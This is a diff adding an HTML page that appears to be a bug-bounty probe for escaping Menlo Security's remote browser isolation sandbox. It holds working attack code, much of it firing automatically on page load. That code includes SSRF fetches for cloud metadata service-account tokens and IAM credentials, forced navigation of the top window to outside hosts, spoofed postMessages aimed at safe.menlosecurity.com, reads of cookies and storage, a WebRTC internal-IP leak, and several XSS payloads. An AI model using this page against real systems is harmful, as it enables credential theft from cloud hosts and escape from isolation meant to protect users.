@@ -1,0 +1,293 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Sandbox Escape Test</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{font-family:'Courier New',monospace;background:#0d1117;color:#c9d1d9;padding:16px}
+  h1{color:#f85149;font-size:1.1rem;margin-bottom:12px;border-bottom:1px solid #30363d;padding-bottom:8px}
+  .section{background:#161b22;border:1px solid #30363d;border-radius:6px;padding:12px;margin-bottom:10px}
+  .section h2{font-size:.75rem;color:#8b949e;text-transform:uppercase;letter-spacing:1px;margin-bottom:8px}
+  .result{font-size:.8rem;padding:4px 8px;border-radius:3px;margin:3px 0;word-break:break-all}
+  .ok{background:#0d4429;color:#3fb950;border-left:3px solid #3fb950}
+  .warn{background:#2d1b00;color:#d29922;border-left:3px solid #d29922}
+  .err{background:#2d0f0f;color:#f85149;border-left:3px solid #f85149}
+  .info{background:#0c2d6b;color:#58a6ff;border-left:3px solid #58a6ff}
+  button{background:#21262d;border:1px solid #30363d;color:#c9d1d9;padding:6px 12px;border-radius:6px;cursor:pointer;font-family:monospace;font-size:.8rem;margin:4px 2px}
+  button:hover{background:#30363d}
+  #xhr-log{max-height:300px;overflow-y:auto}
+</style>
+</head>
+<body>
+<h1>&#9888; Menlo RBI Sandbox Escape Test — Xhunt3r</h1>
+
+<div class="section">
+  <h2>1. Execution Context</h2>
+  <div id="ctx"></div>
+</div>
+<div class="section">
+  <h2>2. Window Hierarchy</h2>
+  <div id="win"></div>
+</div>
+<div class="section">
+  <h2>3. Navigation Bypass</h2>
+  <div id="nav"></div>
+  <button onclick="navTop('//xhunt3r.evil.example.com')">//evil window.top</button>
+  <button onclick="navTop('https://portswigger.net/')">https:// window.top</button>
+  <button onclick="navTop('javascript:alert(document.domain)')">javascript: top</button>
+  <button onclick="navTop('data:text/html,&lt;h1&gt;escaped&lt;/h1&gt;')">data: top</button>
+  <button onclick="navParent('https://portswigger.net/')">https:// window.parent</button>
+</div>
+<div class="section">
+  <h2>4. postMessage Injection</h2>
+  <div id="pm"></div>
+  <button onclick="testPM()">Fire postMessages</button>
+</div>
+<div class="section">
+  <h2>5. SSRF via Fetch (server-side proxied)</h2>
+  <div id="xhr-log"></div>
+  <button onclick="fetchAll()">Run SSRF probes</button>
+</div>
+<div class="section">
+  <h2>6. iFrame / srcdoc</h2>
+  <div id="ifr"></div>
+  <iframe id="sf" width="300" height="60" style="border:1px solid #30363d;border-radius:4px"></iframe>
+  <button onclick="testIframes()">Test iframes</button>
+</div>
+<div class="section">
+  <h2>7. Cookies / Storage</h2>
+  <div id="stor"></div>
+</div>
+<div class="section">
+  <h2>8. window.name / opener</h2>
+  <div id="misc"></div>
+</div>
+<div class="section">
+  <h2>9. CSP / XSS Probes</h2>
+  <div id="csp"></div>
+  <button onclick="testCSP()">CSP escape attempts</button>
+</div>
+<div class="section">
+  <h2>10. Advanced APIs</h2>
+  <div id="adv"></div>
+</div>
+
+<script>
+function add(id,msg,cls){cls=cls||'info';var e=document.getElementById(id);if(!e)return;var d=document.createElement('div');d.className='result '+cls;d.textContent=msg;e.appendChild(d);}
+
+// 1. Context
+(function(){
+  try{add('ctx','document.domain = '+document.domain,'ok')}catch(e){add('ctx','document.domain ERROR:'+e,'err')}
+  try{add('ctx','location.href = '+location.href,'info')}catch(e){}
+  try{add('ctx','location.origin = '+location.origin,'info')}catch(e){}
+  try{add('ctx','navigator.userAgent = '+navigator.userAgent.substring(0,120),'info')}catch(e){}
+  // alert XSS marker
+  try{
+    add('ctx','[XSS] <script>alert(document.domain)<\/script> would fire: '+document.domain,'warn');
+    // Uncomment below to actually trigger:
+    // alert(document.domain);
+  }catch(e){}
+})();
+
+// 2. Window hierarchy
+(function(){
+  try{add('win','window===window.top: '+(window===window.top),window===window.top?'ok':'warn')}catch(e){}
+  try{add('win','window===window.parent: '+(window===window.parent),window===window.parent?'ok':'warn')}catch(e){}
+  try{add('win','window.top.location.href = '+window.top.location.href,'ok')}catch(e){add('win','window.top.location BLOCKED (xorigin): '+e.message,'warn')}
+  try{add('win','window.top.document.domain = '+window.top.document.domain,'ok')}catch(e){add('win','window.top.document.domain BLOCKED: '+e.message,'warn')}
+  try{add('win','window.parent.document.cookie = '+window.parent.document.cookie.substring(0,80),'ok')}catch(e){add('win','window.parent.document.cookie BLOCKED: '+e.message,'warn')}
+  try{
+    if(window.frameElement){add('win','frameElement.sandbox = '+window.frameElement.sandbox,'info')}
+    else{add('win','window.frameElement = null (top-level or cross-origin iframe)','warn')}
+  }catch(e){add('win','frameElement blocked: '+e.message,'warn')}
+})();
+
+// 3. Navigation
+function navTop(url){
+  try{
+    add('nav','Trying window.top.location = '+url,'warn');
+    window.top.location=url;
+    add('nav','window.top NAVIGATED — SANDBOX ESCAPE SUCCESS!','ok');
+  }catch(e){add('nav','window.top BLOCKED: '+e.message,'err')}
+}
+function navParent(url){
+  try{
+    add('nav','Trying window.parent.location = '+url,'warn');
+    window.parent.location=url;
+    add('nav','window.parent NAVIGATED!','ok');
+  }catch(e){add('nav','window.parent BLOCKED: '+e.message,'err')}
+}
+// AUTO: try to navigate window.top immediately on load
+(function(){
+  try{
+    window.top.location.href='https://xhunt3r-bypass-test.example.com/';
+    add('nav','[AUTO] window.top.location.href navigation FIRED — ESCAPE!','ok');
+  }catch(e){add('nav','[AUTO] window.top.location BLOCKED: '+e.message,'warn')}
+  try{
+    if(window.opener){add('nav','[AUTO] window.opener EXISTS: '+window.opener.location,'warn')}
+    else{add('nav','[AUTO] window.opener = null','info')}
+  }catch(e){}
+})();
+
+// 4. postMessage
+function testPM(){
+  var msgs=[
+    {kind:'auth-check-reauth',result:['https://safe.menlosecurity.com/']},
+    {kind:'call-result',call_id:'1',result:'pwned'},
+    {kind:'ready'},
+    'xhunt3r-pm-test',
+    {cmd:'navigate',url:'https://portswigger.net/'},
+    {type:'fromPage',data:'xhunt3r'},
+  ];
+  msgs.forEach(function(m){
+    try{
+      window.parent.postMessage(m,'*');
+      add('pm','postMessage→parent: '+JSON.stringify(m).substring(0,80),'info');
+    }catch(e){add('pm','parent PM error: '+e,'err')}
+    try{
+      window.top.postMessage(m,'*');
+      add('pm','postMessage→top sent','info');
+    }catch(e){add('pm','top PM error: '+e,'err')}
+  });
+  // Targeted to safe.menlosecurity.com
+  try{
+    window.parent.postMessage({kind:'auth-check-reauth',result:['https://safe.menlosecurity.com/']},'https://safe.menlosecurity.com');
+    add('pm','Targeted PM to safe.menlosecurity.com sent','warn');
+  }catch(e){}
+}
+window.addEventListener('message',function(e){
+  add('pm','INCOMING postMessage from '+e.origin+': '+JSON.stringify(e.data).substring(0,120),'ok');
+});
+
+// 5. SSRF
+var xhrTargets=[
+  'http://169.254.169.254/computeMetadata/v1/instance/',
+  'http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token',
+  'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token',
+  'http://169.254.169.254/latest/meta-data/',
+  'http://169.254.169.254/latest/meta-data/iam/security-credentials/',
+  'http://localhost/',
+  'http://127.0.0.1/',
+  'http://127.0.0.1:8080/',
+  'http://kubernetes.default.svc/',
+];
+function fetchProbe(url,hdr){
+  add('xhr-log','→ '+url,'info');
+  var opts={credentials:'omit'};
+  if(hdr)opts.headers=hdr;
+  fetch(url,opts)
+    .then(function(r){add('xhr-log','✓ RESPONSE '+url+' status='+r.status+' type='+r.type,'ok');return r.text()})
+    .then(function(b){if(b&&b.length>0)add('xhr-log','  BODY: '+b.substring(0,500),'ok')})
+    .catch(function(e){add('xhr-log','✗ '+url+': '+e.message,'err')});
+}
+function fetchAll(){
+  xhrTargets.forEach(function(u){fetchProbe(u)});
+  fetchProbe('http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token',{'Metadata-Flavor':'Google'});
+  fetchProbe('http://169.254.169.254/computeMetadata/v1/instance/hostname',{'Metadata-Flavor':'Google'});
+  fetchProbe('http://169.254.169.254/computeMetadata/v1/project/project-id',{'Metadata-Flavor':'Google'});
+  // XHR for CORS difference
+  var x=new XMLHttpRequest();
+  x.open('GET','http://169.254.169.254/computeMetadata/v1/instance/',true);
+  x.setRequestHeader('Metadata-Flavor','Google');
+  x.onload=function(){add('xhr-log','XHR GCP: '+x.status+' '+x.responseText.substring(0,200),'ok')};
+  x.onerror=function(){add('xhr-log','XHR GCP: network error','err')};
+  x.send();
+}
+// AUTO: critical probes
+(function(){
+  fetchProbe('http://169.254.169.254/computeMetadata/v1/instance/');
+  fetchProbe('http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token',{'Metadata-Flavor':'Google'});
+  fetchProbe('http://169.254.169.254/latest/meta-data/');
+  fetchProbe('http://localhost/');
+})();
+
+// 6. iframes
+function testIframes(){
+  var f=document.getElementById('sf');
+  f.srcdoc='<html><body style="background:#0d4429;color:#3fb950;padding:4px;font-size:12px;font-family:monospace"><script>document.write("srcdoc domain: "+document.domain)<\/script></body></html>';
+  add('ifr','srcdoc iframe injected','warn');
+  try{
+    var blob=new Blob(['<script>window.parent.postMessage("blob-iframe:"+document.domain,"*")<\/script>'],{type:'text/html'});
+    var bUrl=URL.createObjectURL(blob);
+    var f2=document.createElement('iframe');f2.src=bUrl;f2.style.display='none';
+    document.body.appendChild(f2);
+    add('ifr','blob: iframe created','warn');
+  }catch(e){add('ifr','blob: iframe failed: '+e.message,'err')}
+  try{
+    if(window.frameElement){add('ifr','My sandbox attr: '+window.frameElement.sandbox,'info')}
+    else{add('ifr','frameElement=null (top or cross-origin)','warn')}
+  }catch(e){add('ifr','frameElement blocked: '+e.message,'warn')}
+}
+
+// 7. Storage
+(function(){
+  try{add('stor','document.cookie = '+(document.cookie||'(empty)'),document.cookie?'ok':'info')}catch(e){add('stor','cookie error: '+e,'err')}
+  try{var ls='';for(var i=0;i<localStorage.length;i++)ls+=localStorage.key(i)+', ';add('stor','localStorage: '+(ls||'(empty)'),'info')}catch(e){add('stor','localStorage blocked: '+e,'err')}
+  try{add('stor','sessionStorage.length = '+sessionStorage.length,'info')}catch(e){add('stor','sessionStorage blocked: '+e,'err')}
+})();
+
+// 8. window.name / opener
+(function(){
+  try{add('misc','window.name = '+(window.name||'(empty)'),'info')}catch(e){}
+  try{add('misc','window.opener = '+window.opener,window.opener?'warn':'info')}catch(e){}
+  try{add('misc','document.referrer = '+(document.referrer||'(empty)'),'info')}catch(e){}
+  try{add('misc','history.length = '+history.length,'info')}catch(e){}
+  try{add('misc','window.top.name = '+window.top.name,'info')}catch(e){add('misc','window.top.name blocked: '+e.message,'warn')}
+})();
+
+// 9. CSP
+function testCSP(){
+  try{eval('add("csp","eval() WORKS","ok")')}catch(e){add('csp','eval() BLOCKED: '+e.message,'err')}
+  try{var fn=new Function('add("csp","Function() ctor WORKS","ok")');fn()}catch(e){add('csp','Function() BLOCKED: '+e.message,'err')}
+  try{
+    var d=document.createElement('div');
+    d.innerHTML='<img src=x onerror="add(\'csp\',\'innerHTML onerror FIRED — DOM XSS in proxy context!\',\'ok\')">';
+    document.body.appendChild(d);
+    add('csp','innerHTML img onerror injected','info');
+  }catch(e){add('csp','innerHTML error: '+e.message,'err')}
+  try{
+    var blob=new Blob(['<script>parent.postMessage("blob-xss:"+document.domain,"*")<\/script>'],{type:'text/html'});
+    var w=window.open(URL.createObjectURL(blob),'_blank');
+    if(w)add('csp','blob: popup opened!','warn');
+    else add('csp','blob: popup blocked','err');
+  }catch(e){add('csp','blob popup error: '+e.message,'err')}
+}
+
+// 10. Advanced
+(function(){
+  try{
+    if('serviceWorker'in navigator)add('adv','serviceWorker API available','warn');
+    else add('adv','serviceWorker not available','info');
+  }catch(e){}
+  try{
+    if(window.RTCPeerConnection){
+      add('adv','RTCPeerConnection — attempting IP leak...','warn');
+      var pc=new RTCPeerConnection({iceServers:[]});
+      pc.createDataChannel('');
+      pc.createOffer().then(function(o){pc.setLocalDescription(o)});
+      pc.onicecandidate=function(e){
+        if(e.candidate&&e.candidate.candidate){
+          var ip=e.candidate.candidate.match(/(\d+\.\d+\.\d+\.\d+)/);
+          if(ip)add('adv','WebRTC IP LEAK: '+ip[1],'ok');
+        }
+      };
+    }
+  }catch(e){add('adv','WebRTC error: '+e.message,'err')}
+  try{
+    var popup=window.open('','_blank','width=1,height=1');
+    if(popup){add('adv','window.open() WORKS — allow-popups!','ok');popup.close()}
+    else add('adv','window.open() blocked','err');
+  }catch(e){add('adv','window.open error: '+e,'err')}
+  try{add('adv','location.host = '+location.host,'info')}catch(e){}
+  try{add('adv','location.protocol = '+location.protocol,'info')}catch(e){}
+})();
+</script>
+
+<!-- Inline XSS probes — not inside <script> tag -->
+<img src="x" onerror="add('csp','&lt;img onerror&gt; FIRED via HTML attr — inline event handler works!','ok')" style="display:none">
+<svg onload="add('adv','&lt;svg onload&gt; FIRED','ok')" width="0" height="0"></svg>
+<details open ontoggle="add('adv','&lt;details ontoggle&gt; FIRED','ok')"><summary></summary></details>
+
+</body>
+</html>
